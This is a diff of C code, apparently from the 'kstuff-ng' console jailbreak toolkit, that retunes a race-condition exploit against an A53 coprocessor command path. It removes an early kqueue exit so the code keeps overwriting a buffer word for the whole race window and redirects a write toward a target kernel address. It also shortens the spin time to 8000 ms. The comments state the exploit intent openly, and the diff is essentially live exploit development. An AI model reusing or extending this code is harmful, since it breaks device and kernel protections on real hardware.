@@ -2714,26 +2714,17 @@ int a53_transport_alias_send_1423(const void *request, uint32_t request_size,
         int events = 0;
         memset(&event, 0, sizeof(event));
         if (spin_ms) {
-            /* Keep overwriting the builder word until the coredump event is
-             * already queued; a fixed short spin can finish before A53 even
-             * starts command 1 under load. */
+            /* Keep overwriting the builder word for the whole race window.
+             * Do not stop at an early kqueue readability notification: the
+             * A53 builder may not have consumed buffer+0x4044 yet. */
             const uint64_t end = alias_1423_now_ms() + spin_ms;
-            const struct timespec poll_ts = {0, 0};
-            uint32_t writes = 0;
             do {
                 if (kernel_copyin(&spin_val, buffer + spin_off,
                                   sizeof(spin_val)) != 0)
                     break;
-                if ((++writes & 0x1fU) == 0) {
-                    const int ev = kevent(kq, NULL, 0, &event, 1, &poll_ts);
-                    if (ev > 0 || (ev < 0 && errno != EINTR)) {
-                        events = ev;
-                        break;
-                    }
-                }
             } while (alias_1423_now_ms() < end);
         }
-        if (events == 0) {
+        {
             const struct timespec timeout = {15, 0};
             events = kevent_retry_eintr(kq, NULL, 0, &event, 1, &timeout);
         }
@@ -2858,7 +2849,7 @@ int a53_transport_alias_race_1423(uint64_t target_va, uint32_t command_no) {
     cmd2->common.command_no = command_no;
     result = a53_transport_alias_send_1423(
         request, sizeof(request), 0x4044U,
-        (uint32_t)(target_va - 0x78004040ULL), 15000U);
+        (uint32_t)(target_va - 0x78004040ULL), 8000U);
 restore:
     if (msgbuf_mdsr_restore(&state) != 0) {
         klog_printf("kstuff-ng: fpkg: [!] alias-1423 race MDSR restore failed; reboot required\n");
